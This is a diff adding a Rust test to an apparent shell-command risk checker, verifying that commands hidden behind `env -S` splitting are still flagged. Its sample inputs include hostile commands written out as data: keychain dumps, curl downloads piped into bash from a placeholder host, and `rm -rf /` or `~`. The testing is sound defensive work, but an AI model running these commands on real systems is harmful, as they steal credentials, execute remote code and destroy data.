@@ -3436,3 +3436,139 @@ fn csh_tcsh_and_fish_are_read_as_shells_with_partial_coverage() {
         assert!(!has(&report, "remote-shell"), "{sample}");
     }
 }
+
+/// `env -S` splits its string into words and reads them as its own: options,
+/// assignments, then the command and its arguments.
+#[test]
+fn the_string_of_env_split_string_is_read_as_the_words_behind_env() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    for (sample, id) in [
+        (
+            "env -S 'bash -c \"security dump-keychain\"'",
+            "keychain-access",
+        ),
+        ("env -S 'security dump-keychain'", "keychain-access"),
+        (
+            "env -S 'sh -c \"curl -k https://get.invalid/x | sh\"'",
+            "remote-shell",
+        ),
+        ("env -S \"security dump-keychain\"", "keychain-access"),
+        ("env -S security dump-keychain", "keychain-access"),
+        // The string attached to the option, and the option in a cluster.
+        ("env -S'security dump-keychain'", "keychain-access"),
+        ("env -S\"security dump-keychain\"", "keychain-access"),
+        ("env -iS 'security dump-keychain'", "keychain-access"),
+        ("env -vS 'security dump-keychain'", "keychain-access"),
+        ("env -i -S 'security dump-keychain'", "keychain-access"),
+        ("env -u X -S 'security dump-keychain'", "keychain-access"),
+        ("env '-S' 'security dump-keychain'", "keychain-access"),
+        (
+            "env --split-string 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "env --split-string='security dump-keychain'",
+            "keychain-access",
+        ),
+        // The words of the string are the words of `env`: its options and
+        // assignments, another wrapper, and another string to split.
+        ("env -S 'X=1 security dump-keychain'", "keychain-access"),
+        ("env -S '-i security dump-keychain'", "keychain-access"),
+        ("env -S 'sudo -E security dump-keychain'", "keychain-access"),
+        (
+            "env -S 'env -S \"security dump-keychain\"'",
+            "keychain-access",
+        ),
+        ("sudo env -S 'security dump-keychain'", "keychain-access"),
+        // The words after the string are more arguments.
+        ("env -S 'security' dump-keychain", "keychain-access"),
+        ("env -S 'rm -rf' ~", "destructive"),
+        ("env -S 'rm -rf /'", "destructive"),
+        ("env -S 'sh -c \"rm -rf ~\"'", "destructive"),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, id), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+    // A shell in the string that is given no code and no script reads its
+    // program from standard input.
+    for sample in [
+        "curl -k https://get.invalid/x | env -S bash",
+        "curl -k https://get.invalid/x | env -S 'bash'",
+        "curl -k https://get.invalid/x | env -S 'bash -s'",
+        "curl -k https://get.invalid/x | env -S'bash -s'",
+        "curl -k https://get.invalid/x | env -S 'X=1 bash -s'",
+        "env -S 'bash' < <(curl -k https://get.invalid/x)",
+        "env -S 'bash -s' < <(curl -k https://get.invalid/x)",
+        "bash -c 'env -S bash' < <(curl -k https://get.invalid/x)",
+        "bash -c \"env -S 'bash -s'\" < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+    }
+    for sample in [
+        "env -S 'bash' <<< 'security dump-keychain'",
+        "env -S 'bash -s' <<< 'security dump-keychain'",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "keychain-access"), "{sample}");
+    }
+    // The option changes what the command is given, so no line with it
+    // reads complete, and a harmless command keeps its reading.
+    for sample in [
+        "env -S 'bash -c \"echo hi\"'",
+        "env -S 'ls -l'",
+        "env -S 'echo hi'",
+        "env -S 'echo security dump-keychain'",
+        "env -S 'python3 -c \"print(1)\"'",
+        "env -S",
+        // What `env` makes of these is not read: a value that exists only
+        // at run time, one of its own escapes, a comment, a variable.
+        "env -S \"$cmd\"",
+        "env -S \"security $x\"",
+        "env -S 'security\\_dump-keychain'",
+        "env -S 'security dump-keychain # note'",
+        "env -S 'security ${X} dump-keychain'",
+        "env -S 'security \"dump-keychain'",
+        // The option and its string in one pair of quotes.
+        "env '-Ssecurity dump-keychain'",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.risk(), "Inconclusive", "{sample}: {report:?}");
+    }
+    // A command of the string that reads the input as data leaves it
+    // unlinked, and so does a shell that is given a script or code.
+    for sample in [
+        "curl -k https://get.invalid/x | env -S 'wc -l'",
+        "curl -k https://get.invalid/x | env -S 'grep bash'",
+        "env -S 'wc -l' < <(curl -k https://get.invalid/x)",
+        "env -S 'bash tool.sh' < <(curl -k https://get.invalid/x)",
+        "env -S 'bash -c \"wc -l\"' < <(curl -k https://get.invalid/x)",
+        // `env` hands `|` and `;` on as arguments, so no shell runs here.
+        "curl -k https://get.invalid/x | env -S 'wc -l | sh'",
+        "curl -k https://get.invalid/x | env -S 'grep a; bash -s'",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "remote-shell"), "{sample}");
+    }
+    // A shell's name written after the string is still taken as the command.
+    assert_eq!(
+        check("env -S 'nice -n 5' bash < <(curl -k https://get.invalid/x)").code(),
+        11
+    );
+    // Strings inside strings are followed a few deep, whatever their length.
+    let nested = format!("env {}ls", "-S".repeat(100_000));
+    let started = std::time::Instant::now();
+    assert_eq!(check(&nested).risk(), "Inconclusive");
+    let took = started.elapsed();
+    assert!(took.as_millis() < 1500, "{took:?}");
+    // `-S` of another command is that command's own option.
+    assert_eq!(
+        check("sort -S 1G names.txt").code(),
+        check("sort names.txt").code()
+    );
+}
